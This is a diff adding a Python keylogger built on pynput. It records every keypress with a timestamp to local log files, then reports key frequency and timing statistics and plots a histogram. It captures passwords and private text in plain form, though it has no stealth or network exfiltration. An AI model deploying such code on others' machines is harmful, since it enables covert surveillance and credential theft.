@@ -1,0 +1,138 @@
+from pynput import keyboard
+import logging
+import threading
+import time
+import statistics
+import matplotlib.pyplot as plt
+
+logging.basicConfig(filename='keylogger.log', level=logging.DEBUG, format='%(asctime)s: %(message)s')
+
+keystrokes = []
+timestamps = []
+durations = []
+
+logging_lock = threading.Lock()
+
+def on_press(key):
+    try:
+        timestamp = time.time()
+        keystrokes.append(key.char)
+        timestamps.append(timestamp)
+        with logging_lock:
+            logging.info(f'Key pressed: {key.char} at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+    except AttributeError:
+        timestamp = time.time()
+        if key == keyboard.Key.space:
+            keystrokes.append(' ')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: SPACE at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.enter:
+            keystrokes.append('\n')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: ENTER at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.backspace:
+            keystrokes.append('[BACKSPACE]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: BACKSPACE at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.tab:
+            keystrokes.append('[TAB]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: TAB at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.shift:
+            keystrokes.append('[SHIFT]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: SHIFT at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.ctrl:
+            keystrokes.append('[CTRL]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: CTRL at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.alt:
+            keystrokes.append('[ALT]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: ALT at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.caps_lock:
+            keystrokes.append('[CAPS LOCK]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: CAPS LOCK at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.esc:
+            keystrokes.append('[ESC]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: ESC at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.up:
+            keystrokes.append('[UP]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: UP at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.down:
+            keystrokes.append('[DOWN]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: DOWN at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.left:
+            keystrokes.append('[LEFT]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: LEFT at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        elif key == keyboard.Key.right:
+            keystrokes.append('[RIGHT]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: RIGHT at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+        else:
+            keystrokes.append(f'[{key}]')
+            timestamps.append(timestamp)
+            with logging_lock:
+                logging.info(f'Key pressed: {key} at {time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(timestamp))}')
+
+def on_release(key):
+    if key == keyboard.Key.esc:
+        return False
+
+def save_keystrokes(filename):
+    with open(filename, 'w') as f:
+        f.write('\n'.join(keystrokes))
+
+def analyze_frequency():
+    from collections import Counter
+    frequency = Counter(keystrokes)
+    with logging_lock:
+        logging.info('Keystroke Frequency Analysis:')
+        for key, count in frequency.items():
+            logging.info(f'{key}: {count} times')
+
+def analyze_duration():
+    if len(timestamps) > 1:
+        durations = [timestamps[i] - timestamps[i-1] for i in range(1, len(timestamps))]
+        avg_duration = statistics.mean(durations)
+        with logging_lock:
+            logging.info(f'Average Keystroke Duration: {avg_duration:.2f} seconds')
+            logging.info(f'Median Keystroke Duration: {statistics.median(durations):.2f} seconds')
+            logging.info(f'Standard Deviation of Keystroke Duration: {statistics.stdev(durations):.2f} seconds')
+
+def visualize_keystrokes():
+    if len(timestamps) > 1:
+        durations = [timestamps[i] - timestamps[i-1] for i in range(1, len(timestamps))]
+        plt.hist(durations, bins=20, edgecolor='black')
+        plt.title('Keystroke Duration Distribution')
+        plt.xlabel('Duration (seconds)')
+        plt.ylabel('Frequency')
+        plt.show()
+
+with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+    try:
+        listener.join()
+    except KeyboardInterrupt:
+        save_keystrokes('keystrokes.txt')
+        analyze_frequency()
+        analyze_duration()
+        visualize_keystrokes()
+        print('Keystrokes saved to keystrokes.txt and analysis completed.')
